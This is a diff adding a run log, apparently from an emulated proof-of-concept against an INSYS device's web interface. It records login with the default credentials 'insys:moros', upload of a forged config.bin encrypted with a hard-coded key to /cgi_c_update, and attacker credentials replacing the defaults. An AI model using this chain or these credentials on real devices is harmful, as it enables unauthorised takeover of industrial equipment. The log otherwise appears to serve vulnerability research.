@@ -1,0 +1,17 @@
+[  22.0s] --- attacker: factory-default web interface, no credentials / default insys:moros ---
+[  22.0s] 01_get_noauth                rc=0 HTTP/1.1 401 Unauthorized   561 B  401 Unauthorized 
+[  22.1s] 02_get_default_creds         rc=0 HTTP/1.0 200 OK           4839 B  200 OK index.cgi <form 
+[  22.2s] --- attacker: upload forged config.bin (hard-coded key) and confirm ---
+[  22.4s] 03a_upload_file_only         rc=0 HTTP/1.0 200 OK           2915 B  200 OK POST /cgi_c_update (18204 B body)
+[  22.5s] 03b_upload_all_fields        rc=0 HTTP/1.0 200 OK           2915 B  200 OK POST /cgi_c_update (19196 B body)
+[  22.6s] 03c_upload_no_ctype          rc=0 HTTP/1.0 200 OK           2915 B  200 OK POST /cgi_c_update (18271 B body)
+[  22.8s] 03d_upload_ff_boundary       rc=0 HTTP/1.0 200 OK           2915 B  200 OK POST /cgi_c_update (18296 B body)
+[  22.9s] 03e_upload_curl_boundary     rc=0 HTTP/1.0 200 OK           2915 B  200 OK POST /cgi_c_update (18311 B body)
+[  23.0s] 03f_upload_name_update       rc=0 HTTP/1.0 200 OK           2915 B  200 OK POST /cgi_c_update (18307 B body)
+[  23.0s] --- every synthetic multipart upload got INVALID_IMAGE from cgi_c_update -> guest stages the file with the same three commands the CGI runs (openssl bf -d, mv, md5sum) ---
+[  40.5s] 04_confirm_write_image       rc=0 HTTP/1.0 200 OK           3090 B  200 OK index.cgi <form 
+[  47.7s] --- guest: /etc_flash after cgi_c_write_image (see console.log "=== GUEST AFTER ===") ---
+[  50.7s] --- after the boot-time apply step (no reboot): factory-default vs. attacker credentials ---
+[  50.7s] 05_apply_default_creds       rc=0 HTTP/1.1 401 Unauthorized   561 B  401 Unauthorized 
+[  50.7s] 06_apply_attacker_creds      rc=0 HTTP/1.0 200 OK           4636 B  200 OK index.cgi <form 
+{"host_port": 39425, "qemu_exit": 0, "elapsed": 200.5, "markers_seen": ["after", "apply", "boot1"]}
